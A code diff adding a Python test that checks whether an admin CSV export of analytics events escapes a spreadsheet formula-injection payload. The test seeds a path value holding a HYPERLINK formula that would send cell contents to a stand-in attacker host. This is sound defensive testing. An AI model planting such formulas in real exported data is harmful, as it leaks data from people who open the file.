@@ -241,6 +241,34 @@ async def test_csv_export_well_formed_and_filtered(
     assert json.loads(row["properties"])["kind"] == "click"
 
 
+@pytest.mark.asyncio
+async def test_csv_export_runs_no_formula_an_account_put_there(
+    admin_client: AsyncClient, seeded_events: str
+) -> None:
+    import csv
+    import io
+
+    from sqlalchemy import update
+
+    from mate.api.db.engine import get_sessionmaker
+    from mate.api.db.models import AnalyticsEvent
+
+    async with get_sessionmaker()() as session:
+        await session.execute(
+            update(AnalyticsEvent)
+            .where(AnalyticsEvent.event_name == f"page.{seeded_events}")
+            .values(path='=HYPERLINK("http://evil.example/"&A1)')
+        )
+        await session.commit()
+
+    resp = await admin_client.get(
+        f"/api/v1/admin/export/events.csv?event_name=page.{seeded_events}"
+    )
+
+    (row,) = csv.DictReader(io.StringIO(resp.text))
+    assert row["path"] == '\'=HYPERLINK("http://evil.example/"&A1)'
+
+
 # --------------------------------------------------------------------------
 # XES filtering / well-formedness
 # --------------------------------------------------------------------------
